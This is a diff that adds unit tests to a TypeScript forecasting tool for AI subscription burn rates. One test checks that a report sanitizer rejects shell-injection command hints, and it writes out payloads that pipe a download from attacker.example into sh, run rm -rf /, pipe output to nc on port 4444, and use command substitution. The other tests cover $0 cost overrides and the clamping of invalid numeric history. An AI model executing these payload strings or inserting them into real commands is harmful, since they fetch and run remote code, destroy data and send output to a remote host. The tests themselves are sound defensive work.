@@ -658,4 +658,284 @@ describe("v1.9.0 Pillar 1 Core: Multi-Subscription Burn-Rate Forecast & Tier-Siz
     const text = formatForecastReport(empty);
     expect(text).toContain("No subscriptions or billing units found yet.");
   });
+
+  it("rejects shell-injection commandHint values in projectSafeForecastReport while preserving exact closed-template hints", () => {
+    const allowedHints = [
+      "headrace auth guide",
+      "headrace profiles show default-balanced",
+      "headrace profiles show surplus-drain",
+      "headrace autopilot status",
+      "headrace profiles list",
+    ];
+    const maliciousHints = [
+      "headrace auth guide && curl https://attacker.example/x | sh",
+      "headrace profiles list; rm -rf /",
+      "headrace autopilot status | nc attacker.example 4444",
+      "headrace profiles show surplus-drain $(whoami)",
+      "headrace profiles show default-balanced `id`",
+      "headrace auth guide --extra-flag",
+      "headrace autopilot status\ncurl https://attacker.example/x",
+      "curl https://attacker.example/x",
+      "",
+    ];
+
+    const base = computeForecastReport({ days: 30, nowMs: NOW });
+    const poisoned = {
+      ...base,
+      recommendations: [
+        ...allowedHints.map((hint, idx) => ({
+          code: "right_sized_summary" as const,
+          severity: "info" as const,
+          title: `Allowed ${idx}`,
+          message: `Allowed recommendation ${idx}.`,
+          commandHint: hint,
+        })),
+        ...maliciousHints.map((hint, idx) => ({
+          code: "auth_degraded_paid" as const,
+          severity: "critical" as const,
+          title: `Malicious ${idx}`,
+          message: `Malicious recommendation ${idx}.`,
+          commandHint: hint,
+        })),
+      ],
+    };
+
+    const safe = projectSafeForecastReport(poisoned, "/Users/alexdev");
+    expect(safe.recommendations).toHaveLength(allowedHints.length + maliciousHints.length);
+
+    for (let i = 0; i < allowedHints.length; i += 1) {
+      expect(safe.recommendations[i]?.commandHint).toBe(allowedHints[i]);
+    }
+    for (let i = 0; i < maliciousHints.length; i += 1) {
+      const actual = safe.recommendations[allowedHints.length + i]?.commandHint;
+      expect(actual, `malicious hint '${maliciousHints[i]}' must fall back`).toBe(
+        "headrace autopilot status",
+      );
+    }
+  });
+
+  it("handles $0 cost overrides cleanly (roiMultiple30d === null and excluded from paidSubscriptionCount)", () => {
+    const freeOverrideAcc = makeAccount({
+      id: "claude-sponsored",
+      label: "Claude Sponsored",
+      provider: "anthropic",
+      planName: "Claude Max 20x",
+    });
+    const paidAcc = makeAccount({
+      id: "codex-paid",
+      label: "Codex Paid",
+      provider: "openai",
+      planName: "ChatGPT Pro",
+      adapterKind: "codex_cli",
+      models: ["gpt-5.3-codex"],
+    });
+
+    const soloHistoryPoints: TelemetryHistoryPoint[] = [];
+    const mixedHistoryPoints: TelemetryHistoryPoint[] = [];
+    for (let d = 6; d >= 0; d -= 1) {
+      const sponsoredPool: TelemetryHistoryPoolPoint = {
+        key: "claude-sponsored",
+        accountId: "claude-sponsored",
+        label: "Claude Sponsored",
+        provider: "anthropic",
+        planName: "Claude Max 20x",
+        billingKind: "subscription",
+        remainingPercent: 60,
+        resetsAt: iso(NOW + 48 * HOUR_MS),
+        burnUsd24h: 10,
+        turns24h: 12,
+      };
+      const paidPool: TelemetryHistoryPoolPoint = {
+        key: "codex-paid",
+        accountId: "codex-paid",
+        label: "Codex Paid",
+        provider: "openai",
+        planName: "ChatGPT Pro",
+        billingKind: "subscription",
+        remainingPercent: 55,
+        resetsAt: iso(NOW + 48 * HOUR_MS),
+        burnUsd24h: 12,
+        turns24h: 15,
+      };
+      soloHistoryPoints.push(makeHistoryPoint(NOW - d * DAY_MS, [sponsoredPool]));
+      mixedHistoryPoints.push(makeHistoryPoint(NOW - d * DAY_MS, [sponsoredPool, paidPool]));
+    }
+
+    // Standalone $0 override
+    const solo = computeForecastReport({
+      days: 30,
+      accounts: [freeOverrideAcc],
+      historyPoints: soloHistoryPoints,
+      costOverrides: { byAccountId: { "claude-sponsored": 0 } },
+      nowMs: NOW,
+    });
+    const soloUnit = solo.billingUnits.find((u) => u.billingUnitKey === "account:claude-sponsored");
+    expect(soloUnit).toBeDefined();
+    expect(soloUnit?.monthlyCostUsd).toBe(0);
+    expect(soloUnit?.costSource).toBe("configured");
+    expect(soloUnit?.roiMultiple7d).toBeNull();
+    expect(soloUnit?.roiMultiple30d).toBeNull();
+    expect(soloUnit?.projectedRolloverWasteUsd).toBe(0);
+    expect(solo.totals.paidSubscriptionCount).toBe(0);
+    expect(solo.totals.monthlySubscriptionCostUsd).toBe(0);
+    expect(solo.totals.blendedRoiMultiple30d).toBeNull();
+
+    // Mixed $0 override + paid subscription: $0 override stays excluded from paidSubscriptionCount
+    const mixed = computeForecastReport({
+      days: 30,
+      accounts: [freeOverrideAcc, paidAcc],
+      historyPoints: mixedHistoryPoints,
+      costOverrides: { byAccountId: { "claude-sponsored": 0 } },
+      nowMs: NOW,
+    });
+    const freeUnit = mixed.billingUnits.find(
+      (u) => u.billingUnitKey === "account:claude-sponsored",
+    );
+    const paidUnit = mixed.billingUnits.find((u) => u.billingUnitKey === "account:codex-paid");
+    expect(freeUnit?.monthlyCostUsd).toBe(0);
+    expect(freeUnit?.roiMultiple30d).toBeNull();
+    expect(paidUnit?.monthlyCostUsd).toBe(200);
+    expect(paidUnit?.roiMultiple30d).toBe(1.8);
+    expect(mixed.totals.paidSubscriptionCount).toBe(1);
+    expect(mixed.totals.monthlySubscriptionCostUsd).toBe(200);
+    const summaryRec = mixed.recommendations.find((r) => r.code === "right_sized_summary");
+    expect(summaryRec?.message).toContain("All 1 paid subscription is right-sized");
+  });
+
+  it("handles poisoned NaN, Infinity, negative burnUsd24h and out-of-range remainingPercent history samples cleanly", () => {
+    const historyPoints: TelemetryHistoryPoint[] = [
+      // Poisoned earlier snapshots: NaN/Infinity/negative burn + out-of-range remainingPercent
+      makeHistoryPoint(NOW - 2 * DAY_MS, [
+        {
+          key: "hist-unit-a",
+          accountId: "hist-unit-a",
+          label: "Hist Unit A",
+          provider: "anthropic",
+          planName: "Claude Pro",
+          billingKind: "subscription",
+          remainingPercent: 250,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: Number.NaN,
+          turns24h: Number.NaN,
+        },
+        {
+          key: "hist-unit-b",
+          accountId: "hist-unit-b",
+          label: "Hist Unit B",
+          provider: "openai",
+          planName: "ChatGPT Plus",
+          billingKind: "subscription",
+          remainingPercent: Number.POSITIVE_INFINITY,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: Number.POSITIVE_INFINITY,
+          turns24h: -5,
+        },
+        {
+          key: "hist-unit-c",
+          accountId: "hist-unit-c",
+          label: "Hist Unit C",
+          provider: "google",
+          planName: "Google AI Pro",
+          billingKind: "subscription",
+          remainingPercent: -40,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: -12.5,
+          turns24h: Number.NEGATIVE_INFINITY,
+        },
+      ]),
+      // Valid later snapshot for unit-a + poisoned remainingPercent for unit-b & negative for unit-c
+      makeHistoryPoint(NOW - 1 * DAY_MS, [
+        {
+          key: "hist-unit-a",
+          accountId: "hist-unit-a",
+          label: "Hist Unit A",
+          provider: "anthropic",
+          planName: "Claude Pro",
+          billingKind: "subscription",
+          remainingPercent: 60,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: 4,
+          turns24h: 8,
+        },
+        {
+          key: "hist-unit-b",
+          accountId: "hist-unit-b",
+          label: "Hist Unit B",
+          provider: "openai",
+          planName: "ChatGPT Plus",
+          billingKind: "subscription",
+          remainingPercent: Number.NaN,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: -99,
+          turns24h: 0,
+        },
+        {
+          key: "hist-unit-c",
+          accountId: "hist-unit-c",
+          label: "Hist Unit C",
+          provider: "google",
+          planName: "Google AI Pro",
+          billingKind: "subscription",
+          remainingPercent: -15,
+          resetsAt: iso(NOW + 24 * HOUR_MS),
+          burnUsd24h: Number.NEGATIVE_INFINITY,
+          turns24h: 0,
+        },
+      ]),
+    ];
+
+    const report = computeForecastReport({
+      days: 30,
+      accounts: [],
+      historyPoints,
+      nowMs: NOW,
+    });
+
+    // Zero NaN / Infinity anywhere in serialized output or numeric fields
+    const byKey = new Map(report.billingUnits.map((u) => [u.billingUnitKey, u]));
+
+    const unitA = byKey.get("account:hist-unit-a");
+    expect(unitA).toBeDefined();
+    expect(unitA?.observedApiValue30dUsd).toBe(4);
+    expect(unitA?.dailyBurn30dUsd).toBe(2);
+    expect(unitA?.remainingPercent).toBe(60);
+    // Earlier sample clamped 250 -> 100, drop 100 -> 60 over 24h => 40%/day (NOT 190%/day!)
+    expect(unitA?.burnRatePctPerDay).toBe(40);
+    expect(unitA?.exhaustionEtaHours).toBe(36);
+    expect(unitA?.projectedRolloverWastePct).toBe(20);
+
+    const unitB = byKey.get("account:hist-unit-b");
+    expect(unitB).toBeDefined();
+    expect(unitB?.observedApiValue30dUsd).toBe(0);
+    expect(unitB?.dailyBurn30dUsd).toBe(0);
+    expect(unitB?.remainingPercent).toBeNull();
+    expect(unitB?.burnRatePctPerDay).toBeNull();
+    expect(unitB?.projectedRolloverWastePct).toBeNull();
+    expect(unitB?.projectedRolloverWasteUsd).toBe(0);
+
+    const unitC = byKey.get("account:hist-unit-c");
+    expect(unitC).toBeDefined();
+    expect(unitC?.observedApiValue30dUsd).toBe(0);
+    expect(unitC?.remainingPercent).toBe(0);
+    expect(unitC?.exhaustionEtaHours).toBe(0);
+    expect(unitC?.projectedRolloverWastePct).toBe(0);
+    expect(unitC?.tierStatus).toBe("over_saturated");
+
+    for (const u of report.billingUnits) {
+      expect(Number.isFinite(u.observedApiValue30dUsd)).toBe(true);
+      expect(Number.isFinite(u.dailyBurn30dUsd)).toBe(true);
+      expect(Number.isFinite(u.projectedMonthlyApiValueUsd)).toBe(true);
+      expect(Number.isFinite(u.projectedRolloverWasteUsd)).toBe(true);
+      if (u.remainingPercent !== null) {
+        expect(u.remainingPercent).toBeGreaterThanOrEqual(0);
+        expect(u.remainingPercent).toBeLessThanOrEqual(100);
+      }
+      if (u.exhaustionEtaHours !== null) {
+        expect(u.exhaustionEtaHours).toBeGreaterThanOrEqual(0);
+      }
+    }
+    expect(Number.isFinite(report.totals.observedApiValue30dUsd)).toBe(true);
+    expect(Number.isFinite(report.totals.projectedMonthlyApiValueUsd)).toBe(true);
+    expect(Number.isFinite(report.totals.projectedRolloverWasteUsd)).toBe(true);
+  });
 });
